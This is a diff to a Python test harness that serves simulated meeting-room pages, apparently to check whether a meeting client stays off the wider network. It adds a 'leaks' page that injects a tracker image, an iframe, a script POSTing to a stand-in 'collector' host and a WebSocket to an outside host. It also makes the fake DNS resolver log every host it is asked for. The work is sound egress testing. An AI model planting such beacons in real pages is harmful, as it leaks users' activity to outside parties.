@@ -115,6 +115,9 @@ by('leave').onclick = () => { tell({ kind: 'left' }); over('You left the meeting
 if (kind === 'away') setTimeout(() => { location.href = 'https://garden.example.org/'; }, 300);
 """
 
+LEAKS = """<iframe src="https://garden.example.org/"></iframe><img src="https://tracker.example.org/x.png">
+<script>fetch('https://collector.example.org/', { method: 'POST', mode: 'no-cors', body: 'x' }).catch(() => {}); new WebSocket('wss://socket.example.org/');</script>"""
+
 PEOPLE = """<!doctype html><meta charset=utf-8><title>The others</title><script>
 const line = new WebSocket(`wss://${location.host}/signal/people`), tell = (what) => line.send(JSON.stringify(what));
 const context = new AudioContext({ sampleRate: 48000 }), all = new Map();
@@ -295,6 +298,7 @@ class Meeting:
         self.left = self.waits = False
         self.pcm, self.pieces = bytearray(), []
         self.relay = Relay()
+        self.looked = set()
         self.app = Starlette(routes=[
             Route("/room/{kind}", self.room), Route("/people", lambda _: Response(PEOPLE, media_type="text/html")),
             Route("/signin", lambda _: Response("<!doctype html><title>Sign in</title><h1>Sign in to continue</h1><label>Email <input></label>", media_type="text/html")),
@@ -332,7 +336,10 @@ class Meeting:
         if kind == "puzzle":
             return Response("<!doctype html><title>Check</title><h1>Verify you're human</h1><div role=checkbox aria-checked=false>I'm not a robot</div>", media_type="text/html")
         self.waits = kind == "waiting"
-        return Response(ROOM, media_type="text/html", headers={"Content-Security-Policy": POLICY if kind == "pictures" else STRICT})
+        if kind == "leaks":
+            return Response(ROOM + LEAKS, media_type="text/html")
+        return Response(ROOM.replace("<button id=showchat>", "<button id=showchat hidden>") if kind == "chatless" else ROOM, media_type="text/html",
+                        headers={"Content-Security-Policy": POLICY if kind == "pictures" else STRICT})
 
     async def signal(self, socket):
         who = socket.path_params["who"]
@@ -377,9 +384,10 @@ class Meeting:
         self.pcm += got
 
     async def look_up(self, host, port):
-        if host in ("turn.example.com", RELAY):
+        self.looked.add(host)
+        if host == "turn.example.com":
             return [RELAY]
-        if host.endswith((".example.com", ".example.org")):
+        if host == "meet.example.com":
             return [PLACE]
         raise OSError("no such name")
 
